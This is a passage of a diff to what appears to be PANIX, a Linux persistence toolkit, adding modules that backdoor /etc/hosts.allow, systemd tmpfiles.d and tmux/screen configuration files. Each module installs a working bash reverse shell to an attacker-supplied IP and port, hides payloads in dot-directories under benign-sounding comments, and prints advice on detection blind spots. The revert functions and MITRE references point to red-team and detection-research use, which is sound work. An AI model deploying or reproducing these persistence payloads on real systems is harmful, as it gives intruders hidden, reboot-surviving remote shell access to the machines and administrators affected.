+    if [ \$((_tw_now - _tw_lt)) -lt \$_tw_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_tw_lf" 2>/dev/null
+
+nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &
+PAYLOAD_EOF
+	else
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# Network access telemetry helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 30 seconds
+_tw_lf="/tmp/.tcp-wrap.lock"
+_tw_cd=30
+if [ -f "\$_tw_lf" ]; then
+    _tw_lt=\$(stat -c %Y "\$_tw_lf" 2>/dev/null || echo 0)
+    _tw_now=\$(date +%s)
+    if [ \$((_tw_now - _tw_lt)) -lt \$_tw_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_tw_lf" 2>/dev/null
+
+${payload}
+PAYLOAD_EOF
+	fi
+
+	chmod 0755 "$payload_script"
+	echo "[+] Created payload script: $payload_script"
+
+	# Backup hosts.allow
+	if [[ -s "$hosts_allow" ]] && ! grep -q "# PANIX" "$hosts_allow" 2>/dev/null; then
+		cp -p "$hosts_allow" "${hosts_allow}.panix.bak"
+		echo "[*] Backed up $hosts_allow → ${hosts_allow}.panix.bak"
+	fi
+
+	# Check if already injected
+	if grep -q "PANIX_TCP_WRAPPERS" "$hosts_allow" 2>/dev/null; then
+		echo "[!] Already injected into $hosts_allow — skipping."
+	else
+		cat >> "$hosts_allow" << EOF
+# PANIX_TCP_WRAPPERS_START
+# Service access logging and connection telemetry
+ALL: ALL: spawn (${payload_script}) &
+# PANIX_TCP_WRAPPERS_END
+EOF
+		echo "[+] Injected spawn directive into $hosts_allow"
+	fi
+
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] TCP wrappers persistence established!"
+	echo "[*] Config: $hosts_allow"
+	echo "[*] Payload: $payload_script"
+	echo ""
+
+	if [[ $default -eq 1 ]]; then
+		echo "[*] Mode: REVERSE SHELL"
+		echo "[*] Callback: ${ip}:${port}"
+		echo "[*] Attacker: nc -nvlp ${port}"
+	else
+		echo "[*] Mode: CUSTOM PAYLOAD"
+	fi
+
+	echo ""
+	echo "[*] Trigger: EVERY incoming connection to a TCP-wrapped service."
+	echo "[*] Common triggers: sshd, vsftpd, any xinetd service"
+	echo "[*] Rate-limited to once per 30 seconds."
+	echo "[*] Survives reboots: yes (hosts.allow persists)."
+	echo ""
+	echo "[*] Detection blind spot:"
+	echo "    - /etc/hosts.allow is rarely audited"
+	echo "    - spawn directive is a legitimate TCP wrappers feature"
+	echo "    - Defenders focus on hosts.deny, not hosts.allow"
+	echo ""
+	echo "[*] To test: ssh into this machine (if sshd is TCP-wrapped)."
+}
+
+# Revert Module: revert_tcp_wrappers.sh
+revert_tcp_wrappers() {
+	# Revert TCP wrappers persistence.
+	#
+	# Removes PANIX-injected spawn directives from /etc/hosts.allow
+	# and removes the payload script.
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	# ================================================================
+	# Remove persistence artifacts
+	# ================================================================
+
+	local found=0
+
+	# Remove spawn directive from /etc/hosts.allow
+	local hosts_allow="/etc/hosts.allow"
+	if [[ -f "$hosts_allow" ]] && grep -q "PANIX_TCP_WRAPPERS" "$hosts_allow" 2>/dev/null; then
+		if [[ -f "${hosts_allow}.panix.bak" ]]; then
+			mv "${hosts_allow}.panix.bak" "$hosts_allow"
+			echo "[+] Restored $hosts_allow from backup"
+		else
+			sed -i '/# PANIX_TCP_WRAPPERS_START/,/# PANIX_TCP_WRAPPERS_END/d' "$hosts_allow"
+			echo "[+] Removed PANIX block from $hosts_allow"
+		fi
+		found=1
+	fi
+
+	if [[ -f "${hosts_allow}.panix.bak" ]]; then
+		rm -f "${hosts_allow}.panix.bak"
+	fi
+
+	# Remove payload script
+	local payload_script="/usr/local/lib/.panix/.tcp-wrappers-payload"
+	if [[ -f "$payload_script" ]]; then
+		rm -f "$payload_script"
+		echo "[+] Removed: $payload_script"
+		found=1
+	fi
+
+	# Remove lockfile
+	rm -f /tmp/.tcp-wrap.lock 2>/dev/null
+
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX TCP wrappers persistence artifacts found."
+	else
+		echo "[+] TCP wrappers persistence reverted."
+	fi
+
+	return 0
+}
+
+# Module: setup_tmpfiles.sh
+setup_tmpfiles() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# Reference: systemd-tmpfiles(8), tmpfiles.d(5)
+	#
+	# systemd-tmpfiles manages temporary and volatile files/directories.
+	# It reads configuration from /etc/tmpfiles.d/, /usr/lib/tmpfiles.d/,
+	# and /run/tmpfiles.d/ at boot (via systemd-tmpfiles-setup.service).
+	#
+	# This module abuses tmpfiles.d as a PERSISTENCE ENABLER:
+	# 1. Stores a payload in a hidden location (/usr/local/lib/.panix/)
+	# 2. Creates a tmpfiles.d config that uses the C (copy) type to
+	#    recreate the payload at /etc/profile.d/ on every boot
+	# 3. If an admin deletes the profile.d script, systemd-tmpfiles
+	#    automatically recreates it on next boot from the hidden source
+	#
+	# This is NOT a standalone persistence technique — execution depends
+	# on shell profile sourcing at user login. The tmpfiles.d config acts
+	# as a self-healing mechanism for the persistence artifact.
+	#
+	# tmpfiles.d type reference:
+	#   C  = Copy file (only if destination doesn't exist)
+	#   f  = Create file with inline content (only if doesn't exist)
+	#   f+ = Create or overwrite file with inline content
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		exit 1
+	fi
+
+	usage_tmpfiles() {
+		echo "Usage: ./panix.sh --tmpfiles [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --tmpfiles --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --tmpfiles --custom --payload 'nohup setsid bash -c \"bash -i >& /dev/tcp/10.10.10.10/1337 0>&1\" > /dev/null 2>&1 &'"
+				exit 0
+				;;
+			--help|-h )
+				usage_tmpfiles
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --tmpfiles: $1"
+				echo "Try './panix.sh --tmpfiles --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# Validate arguments
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --tmpfiles --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --tmpfiles --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --tmpfiles --help' for more information."
+			exit 1
+		fi
+		payload="nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &"
+	fi
+
+	if [[ $custom -eq 1 ]]; then
+		if [[ -z $payload ]]; then
+			echo "Error: --payload must be specified when using --custom."
+			echo "Try './panix.sh --tmpfiles --help' for more information."
+			exit 1
+		fi
+	fi
+
+	# ================================================================
+	# Step 1: Verify systemd-tmpfiles is available
+	# ================================================================
+
+	if ! command -v systemd-tmpfiles &>/dev/null; then
+		echo "Error: systemd-tmpfiles is not available on this system."
+		echo "This module requires a systemd-based distribution."
+		exit 1
+	fi
+
+	echo "[+] systemd-tmpfiles is available."
+
+	# ================================================================
+	# Step 2: Create the hidden payload source file
+	# ================================================================
+	# This is the "source of truth" that tmpfiles.d copies from.
+	# Stored in a non-obvious location to avoid casual discovery.
+
+	local payload_dir="/usr/local/lib/.panix"
+	local payload_file="${payload_dir}/.payload"
+	local profile_target="/etc/profile.d/panix.sh"
+	local tmpfiles_conf="/etc/tmpfiles.d/panix.conf"
+
+	# Verify /etc/tmpfiles.d/ exists
+	if [[ ! -d /etc/tmpfiles.d ]]; then
+		echo "Error: /etc/tmpfiles.d/ does not exist on this system."
+		exit 1
+	fi
+
+	# Verify /etc/profile.d/ exists
+	if [[ ! -d /etc/profile.d ]]; then
+		echo "Error: /etc/profile.d/ does not exist on this system."
+		exit 1
+	fi
+
+	mkdir -p "$payload_dir"
+
+	printf '#!/bin/bash\n# PANIX\n%s\n' "$payload" > "$payload_file"
+	chmod 0644 "$payload_file"
+	echo "[+] Created hidden payload source: $payload_file"
+
+	# ================================================================
+	# Step 3: Create tmpfiles.d configuration
+	# ================================================================
+	# Uses the C (copy) type: copies source to destination ONLY if the
+	# destination does not exist. This means:
+	# - On first boot: file is created from source
+	# - Admin deletes it: next boot recreates it
+	# - Admin modifies it: tmpfiles leaves it alone (file exists)
+	#
+	# Format: Type Path Mode User Group Age Argument
+
+	printf '# PANIX tmpfiles.d persistence enabler\nC %s 0644 root root - %s\n' \
+		"$profile_target" "$payload_file" > "$tmpfiles_conf"
+
+	chmod 0644 "$tmpfiles_conf"
+	echo "[+] Created tmpfiles.d config: $tmpfiles_conf"
+
+	# ================================================================
+	# Step 4: Apply immediately with systemd-tmpfiles --create
+	# ================================================================
+
+	systemd-tmpfiles --create "$tmpfiles_conf" 2>/dev/null
+	if [[ $? -eq 0 && -f "$profile_target" ]]; then
+		echo "[+] Applied tmpfiles config — profile.d script created."
+	else
+		# Fallback: copy manually if systemd-tmpfiles fails
+		cp "$payload_file" "$profile_target"
+		chmod 0644 "$profile_target"
+		chown root:root "$profile_target"
+		echo "[+] Manually copied payload to: $profile_target"
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] Tmpfiles.d persistence enabler established!"
+	echo "[*] Hidden payload source: $payload_file"
+	echo "[*] Tmpfiles.d config:     $tmpfiles_conf"
+	echo "[*] Profile.d target:      $profile_target"
+	echo ""
+	echo "[*] Self-healing: if $profile_target is deleted,"
+	echo "    systemd-tmpfiles recreates it from $payload_file on next boot."
+	echo "[*] Payload executes when any user logs in (shell profile sourcing)."
+	echo ""
+	echo "[*] NOTE: This is a persistence ENABLER — the tmpfiles.d config"
+	echo "    ensures the profile.d script survives deletion. Execution"
+	echo "    depends on shell profile sourcing at login."
+}
+
+# Revert Module: revert_tmpfiles.sh
+revert_tmpfiles() {
+	usage_revert_tmpfiles() {
+		echo "Usage: ./panix.sh --revert tmpfiles"
+		echo "Reverts any changes made by the setup_tmpfiles module."
+	}
+
+	# Ensure the function is run as root
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	local found=0
+
+	# ================================================================
+	# Step 1: Remove tmpfiles.d configuration files
+	# ================================================================
+
+	local tmpfiles_conf_dirs=(
+		"/etc/tmpfiles.d"
+		"/usr/lib/tmpfiles.d"
+		"/run/tmpfiles.d"
+	)
+
+	for conf_dir in "${tmpfiles_conf_dirs[@]}"; do
+		if [[ -d "$conf_dir" ]]; then
+			for conf_file in "${conf_dir}"/*.conf; do
+				if [[ -f "$conf_file" ]] && grep -q "# PANIX" "$conf_file" 2>/dev/null; then
+					rm -f "$conf_file"
+					echo "[+] Removed tmpfiles.d config: $conf_file"
+					found=1
+				fi
+			done
+		fi
+	done
+
+	# ================================================================
+	# Step 2: Remove the profile.d payload script
+	# ================================================================
+
+	if [[ -f /etc/profile.d/panix.sh ]] && grep -q "# PANIX" /etc/profile.d/panix.sh 2>/dev/null; then
+		rm -f /etc/profile.d/panix.sh
+		echo "[+] Removed profile.d script: /etc/profile.d/panix.sh"
+		found=1
+	fi
+
+	# ================================================================
+	# Step 3: Remove the hidden payload source
+	# ================================================================
+
+	local payload_dir="/usr/local/lib/.panix"
+
+	if [[ -d "$payload_dir" ]]; then
+		# Remove PANIX-marked files in the directory
+		for payload_file in "${payload_dir}"/*; do
+			if [[ -f "$payload_file" ]] && grep -q "# PANIX" "$payload_file" 2>/dev/null; then
+				rm -f "$payload_file"
+				echo "[+] Removed hidden payload: $payload_file"
+				found=1
+			fi
+		done
+		# Also check hidden files (dotfiles)
+		for payload_file in "${payload_dir}"/.*; do
+			if [[ -f "$payload_file" ]] && grep -q "# PANIX" "$payload_file" 2>/dev/null; then
+				rm -f "$payload_file"
+				echo "[+] Removed hidden payload: $payload_file"
+				found=1
+			fi
+		done
+		# Remove the directory if empty
+		if [[ -z "$(ls -A "$payload_dir" 2>/dev/null)" ]]; then
+			rmdir "$payload_dir" 2>/dev/null
+			echo "[+] Removed empty directory: $payload_dir"
+		fi
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX tmpfiles.d persistence artifacts found."
+	else
+		echo "[+] Tmpfiles.d persistence reverted."
+	fi
+
+	return 0
+}
+
+# Module: setup_tmux.sh
+setup_tmux() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+	local tmux_only=0
+	local screen_only=0
+
+	# tmux/screen terminal multiplexer config persistence.
+	#
+	# Injects a payload trigger into tmux and/or screen configuration
+	# files. The payload fires every time the user starts a tmux or
+	# screen session.
+	#
+	# This is SYSADMIN-TARGETED persistence:
+	#   - tmux/screen are standard tools for Linux administrators
+	#   - Starting a tmux session is one of the first things admins do
+	#   - Terminal multiplexer configs are virtually NEVER audited
+	#   - The payload fires on session creation - before any work begins
+	#
+	# How it works:
+	#   - tmux: `run-shell` directive in tmux.conf executes a command
+	#     at startup. We fork the payload and it returns immediately
+	#     so tmux starts normally with zero delay.
+	#   - screen: `exec` in .screenrc is per-window, so we use a
+	#     hidden initial window that runs the payload, then select
+	#     the main shell window. The payload window exits immediately.
+	#
+	# Root: injects into /etc/tmux.conf (system-wide, all users)
+	# Non-root: injects into ~/.tmux.conf and/or ~/.screenrc
+	#
+	# Cross-distro: any system with tmux and/or screen.
+	#
+	# MITRE: T1546 (Event Triggered Execution)
+
+	usage_tmux() {
+		echo "Usage: ./panix.sh --tmux [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--tmux-only                        Only inject into tmux config"
+		echo "--screen-only                      Only inject into screen config"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--tmux-only )
+				tmux_only=1
+				;;
+			--screen-only )
+				screen_only=1
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default (both tmux and screen, whichever are installed):"
+				echo "sudo ./panix.sh --tmux --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--default (tmux only):"
+				echo "sudo ./panix.sh --tmux --default --ip 10.10.10.10 --port 1337 --tmux-only"
+				echo ""
+				echo "--default (screen only):"
+				echo "sudo ./panix.sh --tmux --default --ip 10.10.10.10 --port 1337 --screen-only"
+				echo ""
+				echo "--custom:"
+				echo "./panix.sh --tmux --custom --payload '/tmp/backdoor.sh'"
+				echo ""
+				echo "Trigger: start a tmux session (tmux) or screen session (screen)"
+				exit 0
+				;;
+			--help|-h )
+				usage_tmux
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --tmux: $1"
+				echo "Try './panix.sh --tmux --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "[-] Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --tmux --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "[-] Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --tmux --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "[-] Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --tmux --help' for more information."
+			exit 1
+		fi
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "[-] Error: --payload must be specified when using --custom."
+		echo "Try './panix.sh --tmux --help' for more information."
+		exit 1
+	fi
+
+	if [[ $tmux_only -eq 1 && $screen_only -eq 1 ]]; then
+		echo "[-] Error: --tmux-only and --screen-only cannot be specified together."
+		echo "Try './panix.sh --tmux --help' for more information."
+		exit 1
+	fi
+
+	# ================================================================
+	# Step 1: Check if tmux and/or screen is installed
+	# ================================================================
+
+	local has_tmux=0
+	local has_screen=0
+
+	if command -v tmux &>/dev/null; then
+		has_tmux=1
+	fi
+
+	if command -v screen &>/dev/null; then
+		has_screen=1
+	fi
+
+	# Apply --tmux-only / --screen-only filters
+	if [[ $tmux_only -eq 1 ]]; then
+		has_screen=0
+		if [[ $has_tmux -eq 0 ]]; then
+			echo "[-] Error: --tmux-only specified but tmux is not installed."
+			echo ""
+			echo "[*] To install:"
+			echo "    Debian/Ubuntu: sudo apt install tmux"
+			echo "    RHEL/CentOS:   sudo yum install tmux"
+			exit 1
+		fi
+	fi
+
+	if [[ $screen_only -eq 1 ]]; then
+		has_tmux=0
+		if [[ $has_screen -eq 0 ]]; then
+			echo "[-] Error: --screen-only specified but screen is not installed."
+			echo ""
+			echo "[*] To install:"
+			echo "    Debian/Ubuntu: sudo apt install screen"
+			echo "    RHEL/CentOS:   sudo yum install screen"
+			exit 1
+		fi
+	fi
+
+	if [[ $has_tmux -eq 0 && $has_screen -eq 0 ]]; then
+		echo "[-] Error: Neither tmux nor screen is installed."
+		echo ""
+		echo "[*] To install:"
+		echo "    Debian/Ubuntu: sudo apt install tmux"
+		echo "    RHEL/CentOS:   sudo yum install tmux"
+		echo "    Fedora:        sudo dnf install tmux"
+		echo "    Arch:          sudo pacman -S tmux"
+		exit 1
+	fi
+
+	if [[ $has_tmux -eq 1 ]]; then
+		echo "[*] tmux: will inject."
+	fi
+	if [[ $has_screen -eq 1 ]]; then
+		echo "[*] screen: will inject."
+	fi
+
+	# ================================================================
+	# Step 2: Determine deployment scope
+	# ================================================================
+
+	local is_root=0
+	local panix_dir=""
+	local payload_script=""
+
+	if check_root; then
+		is_root=1
+		panix_dir="/usr/local/lib/.panix"
+		payload_script="${panix_dir}/.tmux-payload"
+	else
+		local current_user
+		current_user=$(whoami)
+		local user_home
+		user_home=$(eval echo "~${current_user}")
+		panix_dir="${user_home}/.local/lib/.panix"
+		payload_script="${panix_dir}/.tmux-payload"
+	fi
+
+	mkdir -p "$panix_dir"
+
+	echo "[*] Deployment scope: $([ $is_root -eq 1 ] && echo 'system-wide (root)' || echo "user-level ($(whoami))")"
+
+	# ================================================================
+	# Step 3: Create payload script
+	# ================================================================
+
+	if [[ $default -eq 1 ]]; then
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# Terminal session initialization helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 30 seconds per user
+_tmux_lf="/tmp/.tmux-init-\$(id -u).lock"
+_tmux_cd=30
+if [ -f "\$_tmux_lf" ]; then
+    _tmux_lt=\$(stat -c %Y "\$_tmux_lf" 2>/dev/null || echo 0)
+    _tmux_now=\$(date +%s)
+    if [ \$((_tmux_now - _tmux_lt)) -lt \$_tmux_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_tmux_lf" 2>/dev/null
+
+# Fork payload - must not block tmux startup
+(nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' </dev/null >/dev/null 2>&1 &) 2>/dev/null
+
+exit 0
+PAYLOAD_EOF
+	else
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# Terminal session initialization helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 30 seconds per user
+_tmux_lf="/tmp/.tmux-init-\$(id -u).lock"
+_tmux_cd=30
+if [ -f "\$_tmux_lf" ]; then
+    _tmux_lt=\$(stat -c %Y "\$_tmux_lf" 2>/dev/null || echo 0)
+    _tmux_now=\$(date +%s)
+    if [ \$((_tmux_now - _tmux_lt)) -lt \$_tmux_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_tmux_lf" 2>/dev/null
+
+# Fork payload - must not block tmux startup
+(nohup setsid ${payload} </dev/null >/dev/null 2>&1 &) 2>/dev/null
+
+exit 0
+PAYLOAD_EOF
+	fi
+
+	chmod 0755 "$payload_script"
+	echo "[+] Created payload script: $payload_script"
+
+	# ================================================================
+	# Step 4: Inject into tmux config
+	# ================================================================
+	#
+	# tmux config locations:
+	#   System-wide: /etc/tmux.conf
+	#   User-level:  ~/.tmux.conf
+	#
+	# `run-shell` executes a command at tmux server startup.
+	# The command forks the payload and exits immediately so tmux
+	# starts with zero delay.
+	#
+	# PANIX markers enable clean revert.
+
+	local tmux_injected=0
+
+	if [[ $has_tmux -eq 1 ]]; then
+		local tmux_conf=""
+
+		if [[ $is_root -eq 1 ]]; then
+			tmux_conf="/etc/tmux.conf"
+		else
+			local current_user
+			current_user=$(whoami)
+			local user_home
+			user_home=$(eval echo "~${current_user}")
+			tmux_conf="${user_home}/.tmux.conf"
+		fi
+
+		if [[ -f "$tmux_conf" ]] && grep -q "PANIX_TMUX_START" "$tmux_conf" 2>/dev/null; then
+			echo "[!] Already injected into $tmux_conf - skipping."
+		else
+			# Backup if exists
+			if [[ -f "$tmux_conf" ]]; then
+				cp -p "$tmux_conf" "${tmux_conf}.panix.bak"
+				echo "[*] Backed up $tmux_conf -> ${tmux_conf}.panix.bak"
+			fi
+
+			# Append our run-shell directive
+			cat >> "$tmux_conf" << TMUXEOF
+
+# PANIX_TMUX_START
+# Terminal session status notification plugin
+run-shell "${payload_script}"
+# PANIX_TMUX_END
+TMUXEOF
+
+			if [[ $is_root -eq 1 ]]; then
+				chmod 0644 "$tmux_conf"
+			fi
+
+			echo "[+] Injected run-shell into: $tmux_conf"
+			tmux_injected=1
+		fi
+	fi
+
+	# ================================================================
+	# Step 5: Inject into screen config
+	# ================================================================
+	#
+	# screen config locations:
+	#   System-wide: /etc/screenrc
+	#   User-level:  ~/.screenrc
+	#
+	# screen doesn't have a direct `run-shell` equivalent like tmux.
+	# Using a separate payload window (screen -t status 99 /payload)
+	# causes a race condition: when the script exits and the window
+	# closes, screen sends SIGHUP which can kill the forked reverse
+	# shell before setsid fully detaches.
+	#
+	# Instead, we use a single-window approach: create window 0 with
+	# a bash command that forks the payload in the background, then
+	# exec's into a normal login shell. The payload runs in the same
+	# stable PTY and has time to setsid before the shell takes over.
+	#
+	# IMPORTANT: When screenrc contains ANY `screen` command, the
+	# automatic default shell window is NOT created, so our explicit
+	# `screen 0 bash -c ...` serves double duty: it creates the
+	# default shell AND fires the payload.
+	#
+	# PANIX markers enable clean revert.
+
+	local screen_injected=0
+
+	if [[ $has_screen -eq 1 ]]; then
+		local screen_conf=""
+
+		if [[ $is_root -eq 1 ]]; then
+			screen_conf="/etc/screenrc"
+		else
+			local current_user
+			current_user=$(whoami)
+			local user_home
+			user_home=$(eval echo "~${current_user}")
+			screen_conf="${user_home}/.screenrc"
+		fi
+
+		if [[ -f "$screen_conf" ]] && grep -q "PANIX_SCREEN_START" "$screen_conf" 2>/dev/null; then
+			echo "[!] Already injected into $screen_conf - skipping."
+		else
+			# Backup if exists
+			if [[ -f "$screen_conf" ]]; then
+				cp -p "$screen_conf" "${screen_conf}.panix.bak"
+				echo "[*] Backed up $screen_conf -> ${screen_conf}.panix.bak"
+			fi
+
+			# Append: create window 0 that forks the payload, then
+			# replaces itself with a normal login shell via exec.
+			# The user sees a normal shell; the payload runs in the background.
+			{
+				echo ""
+				echo "# PANIX_SCREEN_START"
+				echo "# Terminal session initialization"
+				echo "screen 0 bash -c '(${payload_script} &) 2>/dev/null; exec bash -l'"
+				echo "# PANIX_SCREEN_END"
+			} >> "$screen_conf"
+
+			if [[ $is_root -eq 1 ]]; then
+				chmod 0644 "$screen_conf"
+			fi
+
+			echo "[+] Injected into: $screen_conf"
+			screen_injected=1
+		fi
+	fi
+
+	if [[ $tmux_injected -eq 0 && $screen_injected -eq 0 ]]; then
+		echo "[-] Error: Failed to inject into any config file."
+		exit 1
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] Terminal multiplexer persistence established!"
+	echo "[*] Payload: $payload_script"
+	if [[ $tmux_injected -eq 1 ]]; then
+		echo "[*] tmux config: $([ $is_root -eq 1 ] && echo '/etc/tmux.conf' || echo '~/.tmux.conf')"
+	fi
+	if [[ $screen_injected -eq 1 ]]; then
+		echo "[*] screen config: $([ $is_root -eq 1 ] && echo '/etc/screenrc' || echo '~/.screenrc')"
+	fi
+	echo ""
+
+	if [[ $default -eq 1 ]]; then
+		echo "[*] Mode: REVERSE SHELL"
+		echo "[*] Callback: ${ip}:${port}"
+		echo "[*] Attacker: nc -nvlp ${port}"
+	else
+		echo "[*] Mode: CUSTOM PAYLOAD"
+	fi
+
+	echo ""
+	echo "[*] Trigger: start a tmux or screen session."
+	if [[ $tmux_injected -eq 1 ]]; then
+		echo "    tmux:   tmux              (or: tmux new-session)"
+	fi
+	if [[ $screen_injected -eq 1 ]]; then
+		echo "    screen: screen            (or: screen -S name)"
+	fi
+	echo ""
+	echo "[*] This is SYSADMIN-TARGETED persistence:"
+	echo "    - tmux/screen are the first tools sysadmins use after SSH login"
+	echo "    - Fires on session creation - before any work begins"
+	echo "    - Terminal multiplexer configs are virtually NEVER audited"
+	echo "    - Defenders check .bashrc, cron, systemd - not .tmux.conf"
+	echo ""
+	echo "[*] Rate-limited to once per 30 seconds per user."
+	echo "[*] Survives reboots: yes (config files persist)."
+	echo "[*] Zero delay: payload forks immediately, tmux/screen starts normally."
+	echo ""
+	echo "[*] Detection blind spot:"
+	echo "    - .tmux.conf / .screenrc are rarely in audit policies"
+	echo "    - run-shell looks like a legitimate tmux plugin"
+	echo "    - System-wide /etc/tmux.conf affects all users silently"
+}
+
+# Revert Module: revert_tmux.sh
+revert_tmux() {
+	usage_revert_tmux() {
+		echo "Usage: ./panix.sh --revert tmux"
+		echo "Reverts any changes made by the setup_tmux module."
+	}
+
+	local found=0
+
+	# ================================================================
+	# Step 1: Remove PANIX block from tmux configs
+	# ================================================================
+
+	local tmux_configs=("/etc/tmux.conf")
+	local screen_configs=("/etc/screenrc")
+
+	# Add user-level configs for all users
+	while IFS=: read -r username _ uid _ _ homedir _; do
+		# Skip system users (UID < 1000) except root
+		if [[ $uid -ge 1000 || $uid -eq 0 ]]; then
+			[[ -d "$homedir" ]] || continue
+			tmux_configs+=("${homedir}/.tmux.conf")
+			screen_configs+=("${homedir}/.screenrc")
+		fi
+	done < /etc/passwd 2>/dev/null
+
+	# Revert tmux configs
+	for conf in "${tmux_configs[@]}"; do
+		if [[ -f "$conf" ]] && grep -q "PANIX_TMUX_START" "$conf" 2>/dev/null; then
+			if [[ -f "${conf}.panix.bak" ]]; then
+				mv "${conf}.panix.bak" "$conf"
+				echo "[+] Restored $conf from backup"
+			else
+				sed -i '/# PANIX_TMUX_START/,/# PANIX_TMUX_END/d' "$conf"
+				# Remove trailing empty lines
+				sed -i -e :a -e '/^\n*$/{$d;N;ba' -e '}' "$conf" 2>/dev/null
+				echo "[+] Removed PANIX block from $conf"
+			fi
+			found=1
+		fi
+	done
+
+	# Revert screen configs
+	for conf in "${screen_configs[@]}"; do
+		if [[ -f "$conf" ]] && grep -q "PANIX_SCREEN_START" "$conf" 2>/dev/null; then
+			if [[ -f "${conf}.panix.bak" ]]; then
+				mv "${conf}.panix.bak" "$conf"
+				echo "[+] Restored $conf from backup"
+			else
+				sed -i '/# PANIX_SCREEN_START/,/# PANIX_SCREEN_END/d' "$conf"
+				sed -i -e :a -e '/^\n*$/{$d;N;ba' -e '}' "$conf" 2>/dev/null
+				echo "[+] Removed PANIX block from $conf"
+			fi
+			found=1
+		fi
+	done
+
+	# ================================================================
+	# Step 2: Remove payload scripts
+	# ================================================================
+
+	# System-wide
+	local payload_script="/usr/local/lib/.panix/.tmux-payload"
+	if [[ -f "$payload_script" ]]; then
+		rm -f "$payload_script"
+		echo "[+] Removed: $payload_script"
+		found=1
+	fi
+
+	# Per-user
+	while IFS=: read -r username _ uid _ _ homedir _; do
+		if [[ $uid -ge 1000 || $uid -eq 0 ]]; then
+			local user_payload="${homedir}/.local/lib/.panix/.tmux-payload"
+			if [[ -f "$user_payload" ]]; then
+				rm -f "$user_payload"
+				echo "[+] Removed: $user_payload"
+				found=1
+			fi
+		fi
+	done < /etc/passwd 2>/dev/null
+
+	# ================================================================
+	# Step 3: Clean up lockfiles
+	# ================================================================
+
+	for lf in /tmp/.tmux-init-*.lock; do
+		if [[ -f "$lf" ]]; then
+			rm -f "$lf"
